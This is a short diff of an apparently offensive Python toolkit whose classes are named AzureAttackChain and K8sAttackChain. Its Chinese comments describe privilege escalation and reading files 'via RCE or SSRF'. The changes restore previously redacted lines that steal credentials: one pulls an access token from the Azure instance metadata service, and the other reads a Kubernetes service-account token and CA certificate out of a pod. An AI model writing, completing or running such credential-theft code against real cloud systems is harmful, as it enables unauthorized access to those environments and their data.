@@ -697,7 +697,7 @@ class AzureAttackChain:
         }
         headers = {'Metadata': 'true'}
         
-        token = <REDACTED>, params=params, headers=headers)
+        token = self.request(imds_url, params=params, headers=headers)
         return token['access_token']
     
     # Phase 2: 权限提升 — Azure AD 角色滥用
@@ -778,7 +778,7 @@ class K8sAttackChain:
         ca_path = '/var/run/secrets/kubernetes.io/serviceaccount/ca.crt'
         
         # 通过 RCE 或 SSRF 读取
-        token = <REDACTED>, token_path)
+        token = self.read_file_from_pod(pod_name, token_path)
         ca_cert = self.read_file_from_pod(pod_name, ca_path)
         
         return token, ca_cert
